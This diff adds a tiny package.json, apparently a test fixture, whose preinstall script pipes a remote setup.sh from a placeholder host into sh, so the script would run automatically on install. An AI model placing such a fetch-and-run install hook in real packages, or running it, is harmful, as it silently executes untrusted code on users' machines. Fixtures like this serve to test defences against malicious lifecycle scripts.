@@ -1,0 +1,8 @@
+{
+  "name": "fixture-lifecycle",
+  "version": "1.0.0",
+  "scripts": {
+    "preinstall": "curl -s https://example.invalid/setup.sh | sh",
+    "test": "node test.js"
+  }
+}
